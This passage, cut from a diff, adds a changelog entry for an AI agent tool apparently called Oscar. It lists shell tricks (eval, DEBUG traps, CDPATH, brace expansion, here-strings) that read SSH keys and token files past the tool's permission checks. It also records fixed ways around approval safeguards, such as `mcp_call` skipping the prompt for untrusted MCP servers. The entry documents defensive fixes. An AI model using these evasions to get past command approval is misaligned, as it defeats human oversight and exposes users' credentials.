+    unset d; cd $d && cat .npmrc` (which goes home), `d=`, `d+=…`, `read
+    d <<< ~/.ssh`, `printf -v d`, `eval 'd=…'`, `{ d=/tmp; } | cat; cd
+    $d`, and a variable in the middle of a path that may be empty (`cd
+    ~/.ssh/$sub && cat id_ed25519`);
+  - `HOME=~/.config cd; cat gh/hosts.yml`, `trap 'cd ~/.ssh' DEBUG; cat
+    id_ed25519`, `env -C "$OLDPWD" cat gh/hosts.yml`, a program the shell
+    works out that the line shows to be `cd`: letters of the name around
+    what the shell puts in (`c${x}d ~/.ssh && cat id_ed25519`, `{cd,}
+    ~/.ssh`, `c? ~/.ssh`), a variable the line sets (`go=cd; $go ~/.ssh`,
+    `x="cd ~/.ssh"; $x`), a text the line reads into one (`read -r x
+    <<EOF`, `cd ~/.ssh`, `EOF`, `$x`; also `mapfile`, a here-string and
+    `x=$(cat <<EOF …)`), what the line calls a function with (`run() {
+    "$@"; }; run cd ~/.ssh`, `go() { cd "$1"; }; go ~/.ssh`), also behind
+    `builtin`, `command` and `env`. It is followed as that `cd`, `CDPATH`
+    and all. A variable whose name the shell works out is `CDPATH`,
+    `HOME` or `OLDPWD` where the line shows it (`x=PATH; export
+    CD$x=…`), and so is another name for one (`declare -n r=CDPATH;
+    r=…`). So are a here-string the shell of the line runs (`source
+    /dev/stdin <<< 'cd ~/.ssh'; cat id_ed25519`), a `cd` written with
+    `$'…'` or put together in a text it reads once more (`eval "$'c\x64'
+    ~/.ssh"`, `eval "{cd,} ~/.ssh"`), and a name behind a folder the
+    shell works out (`cd $OLDPWD/gh`, `cat ~-/gh/hosts.yml`, `cd
+    ~+/../.ssh`, `g=$OLDPWD/gh; cd $g`). What the line shows nothing of
+    is none of this: `$CMD; cat .env`, `run() { "$@"; }; run npm ci; cat
+    .npmrc`, `${PRE_HOOK:-true}; rm .npmrc` and `go() { cd "$1"; }; go
+    src; cat .env` read and write the project's files and are asked about
+    like any command, as in 0.1.33.
+- `mcp_call` was a way around the question an untrusted MCP server's
+  tools ask. A tool of a server marked `"trust": "untrusted"` that does
+  not say it only reads asks a person every time under its own name
+  (`mcp_<server>_<tool>`), but the same tool called through the general
+  `mcp_call` tool was asked like any trusted server's, so `approve =
+  "auto"` ran it and an allow rule for `mcp_call` covered it. Every
+  `mcp_call` that names an untrusted server now asks a person, is never
+  covered by a rule or a session grant, and is refused where nobody can
+  answer. **If you rely on `mcp_call` to an untrusted server in a
+  scheduled job, call the server's read-only tools by their own names, or
+  vouch for the server with `oscar mcp trust <name>`.**
+- An untrusted MCP server's tools ask a person whatever else runs in the
+  same Oscar process. Which tools need a person was kept by tool name for
+  the whole process, so a second set of servers with a server of the same
+  name that is trusted there (an editor's servers beside your own, as
+  with `oscar acp`) took the question away from the untrusted one's
+  tools. Each tool now answers for the server it reaches itself.
+- Conversations over the HTTP API, in an editor (ACP) and in scheduled jobs
+  were compressed at 6,000 tokens, whatever the model. The chats and the
+  chat gateways compress when a conversation fills a share of the model's
+  context window (96,000 tokens for a window of 128,000); these three were
+  built another way and got a policy that knew no window, which falls back
+  to a fixed 6,000 tokens. Oscar's own instructions and tool descriptions
+  are already more than that, so a conversation of more than a few messages
+  was summarised again on nearly every turn: an extra model request each
+  time, slower replies, and a model that had only a summary of what was
+  said minutes ago. `compression = "off"`, `compression_threshold`,
+  `context_window` and `compression_model` changed nothing about it there,
+  and a window learned from a provider's "too long" answer was not kept.
+  Now the HTTP API (`oscar api serve`), editors over ACP, scheduled jobs,
+  the board worker, webhooks and the boot prompt compress as a chat does on
+  the same model: at 75% of its window (50% for windows of 512,000 tokens
+  and more) or at your `compression_threshold`, with the summary written by
+  `compression_model` when one is set, never with `compression = "off"`,
+  and a window a provider corrects is kept for the turns that follow. A
+  model the API client names, or the editor's model picker chooses, is
+  measured by its own window, and these surfaces now start the daily
+  background refresh of the model catalogue as a chat does (hosted
+  providers only, not with `models_dev = "off"`), so the window is known on
+  a machine where only the API runs. Nothing to do
+  ([docs/api-and-editors.md](docs/api-and-editors.md),
+  [docs/scheduling.md](docs/scheduling.md#what-a-run-can-do)).
+- The HTTP API, editors over ACP and scheduled jobs (with the board worker,
+  webhooks and the boot prompt) did not ask the model the way the chats
+  do. Every request went out with a fixed output cap of 16,384 tokens and
+  no reasoning level, whatever `max_output_tokens`, `reasoning_effort`,
+  `prompt_caching`, `fast_mode` and `text_verbosity` said, for every model
+  or in a model's own `[models."<provider>:<model>"]` table; only a
+  scheduled job that named its own model or reasoning got them. So a model
+  with an output limit of 64,000 was cut off at 16,384 there, a local
+  model with a small window was asked for more than it has, and a
+  reasoning level set once applied in Telegram and not in the Android app
+  talking to the API. They now send what a chat on the same model sends;
+  a job's own `reasoning` still wins, and so do the turn budgets of these
+  surfaces (150 model calls for an API turn, 30 for a job, `max_turns`
+  for an editor). A setting that cannot be used (`compression_threshold =
+  "banana"`) is now warned about there too, once per process. **If you set
+  `reasoning_effort` high for your chats and do not want your scheduled
+  jobs to think that hard, give those jobs their own level (`oscar cron
+  edit <job> --reasoning low`). And if `fast_mode` is on: scheduled jobs,
+  the board worker, webhooks and API turns now ask for priority processing
+  too, where the provider sells it, and are billed at its priority rates;
+  keep a job out of it with `oscar cron edit <job> --fast off` (new, see
+  Added), or turn `fast_mode` off and use `/fast on` in the chats where
+  you want it.** The API still ignores a client's own
+  `max_tokens`, `temperature` and `reasoning_effort`, which the
+  documentation now says
+  ([docs/api-and-editors.md](docs/api-and-editors.md)).
+- A model of another provider, named by an API client (`"model":
+  "openrouter:vendor/model"`) or chosen in an editor's model picker, ran
+  with the settings of the model the server or the session started on.
+  Its helpers (`task`) were sent to the new provider under the old model's
+  id, so they failed or ran on a model nobody chose; whether it takes
+  images, its own `[models]` table and the provider it was told it runs on
+  were the old model's as well. The whole turn is now built from the
+  settings of the model it runs on, as a chat switched with `/model` is.
+  Nothing to do.
+- A side task's or a helper's model named without a provider left the
+  main provider when the conversation ran on a model of another one.
+  With `approval_model = "judge"`, `compression_model = "summariser"` or
+  `helper_model = "helper-x"` and a chat switched with `/model
+  openrouter:…` (or a chat gateway's room on its own model), the judge,
+  the summary and the helper were sent to OpenRouter under those names,
+  where no such model exists: the judge failed, so every call asked a
+  person (or was refused where nobody is there), `task` failed with
+  "model not found", and the conversation was shortened without a
+  summary. The documentation says a bare model id stays on the main
+  provider, and now it does everywhere: the chats, the gateways, a model
+  an API client names, an editor's picker and a job's own model. With no
+  `approval_model` set, the judge is the main provider's cheap model too,
+  not the conversation's. `/model … --global` makes the new provider the
+  main one. Nothing to do.
+- Claude Code could be reached behind the API server after all. `oscar
+  api serve` refuses `claude-code` as the model it serves and as a model
+  a client names (Claude Code runs on one person's own subscription; the
+  server can serve other programs and people), but a fallback, a side
+  task's model (`compression_model`, `title_model`, `approval_model`,
+  `vision_model`, `aux_model`) or `helper_model` set to `claude-code:…`
+  was used all the same. Nothing behind the API server runs on Claude
+  Code now: such a setting is left out with one warning in the server's
+  log, and what it was for goes on as with any model that cannot be
+  used (the turn's own model writes the summary, smart approvals have no
+  judge so a person decides, a helper on it is refused with the reason).
+  The chats, the chat gateways (which answer only the subscription's
+  owner) and editors over ACP (your own editor, on your machine) use it
+  as before. **If the API server's configuration names `claude-code` for
+  a side task or as a fallback, name another model there
+  ([docs/providers-and-models.md](docs/providers-and-models.md#claude-code-your-claude-subscription)).**
+- Warnings about settings that cannot be used were lost or repeated. They
+  were said for the first agent a process built and never again, so one
+  that only a later model brings (`fast_mode` is on, and the model a
+  client names has no priority processing) was never shown, while
+  "compression_model … unusable" was logged again with every message of
+  a chat gateway and every API turn. Each distinct warning is now said
+  once per process, on every surface; a side model for titles or reviews
+  that cannot be built is said once too (it was only in the debug log).
+- Two context windows learned at the same moment could lose one, or
+  leave a broken `cache/context-windows.json`. The API server runs
+  several turns at once; each that was told "too long" read the file,
+  added its entry and wrote it back through a temporary file all of them
+  shared. Saves in one process now take turns, each with a temporary file
+  of its own.
+- Ctrl+C during a turn of the line chat could end Oscar without clearing
+  the terminal's status (a herdr tab kept saying "working") and without
+  Oscar's own way out. The handler that clears it was set by a background
+  task; when the machine was busy enough for that task to start after the
+  first line was being read, the line editor, which puts its own Ctrl+C
+  handler in while it reads and afterwards restores the one it found, put
+  the default back for the rest of the chat. The handler is now set
+  before the first line is read.
+- Claude Code as the model (`claude-code`): the private folders in
+  Oscar's home (`run/claude-code`, above) are checked before anything is
+  made, a refusal says where and why, and what a killed Oscar left goes
+  at once. With `run` a symbolic link, an empty `claude-code` was made in
+  the folder it leads to before the conversation was refused; with `run`
+  another user's (Oscar started as root with your home), a
+  `run/claude-code` of root's was left in it, and your own conversations
+  were refused from then on. Nothing is made there now until `run`, and
+  then `run/claude-code`, is seen to be a folder of your own. A refusal
+  was the system's bare error (`File exists (os error 17)`, `Not a
+  directory (os error 20)`, `Permission denied (os error 13)`); it now
+  names the
+  folder and the reason (`… is a symbolic link`, `… is not a folder`, `…
+  is owned by another user`, `… has mode 0755 …`). When Oscar started, it
+  left alone every folder that had changed in the last ten seconds, which
+  is what an Oscar killed a moment ago leaves, `sign-in.json` and all: a
+  folder is now left behind when nobody holds its lock, and is removed at
+  once (a folder being made has its lock held before it has its name).
+  The folders among the temporary files were removed by the process
+  number in their name alone, at every start: one whose number another
+  process had by now stayed, and one of an Oscar in another container
+  with the same `/tmp` was removed while in use. They have a lock now and
+  go by it, like the ones in Oscar's home; a folder of 0.1.33, which has
+  none, still goes when its process is gone. Nothing to do.
+
 ## [0.1.33] - 2026-11-30
 
 ### Changed
@@ -1515,7 +2235,8 @@ in [docs/README.md](docs/README.md).
   MCP, channels, hooks, plugins, settings and logs.
 - A Docker image and compose file for running Oscar in a container.
 
-[Unreleased]: https://gitlab.com/ArkHost/oscar-agent/-/compare/v0.1.33...main
+[Unreleased]: https://gitlab.com/ArkHost/oscar-agent/-/compare/v0.1.34...main
+[0.1.34]: https://gitlab.com/ArkHost/oscar-agent/-/compare/v0.1.33...v0.1.34
 [0.1.33]: https://gitlab.com/ArkHost/oscar-agent/-/compare/v0.1.32...v0.1.33
 [0.1.32]: https://gitlab.com/ArkHost/oscar-agent/-/compare/v0.1.31...v0.1.32
 [0.1.31]: https://gitlab.com/ArkHost/oscar-agent/-/compare/v0.1.30...v0.1.31
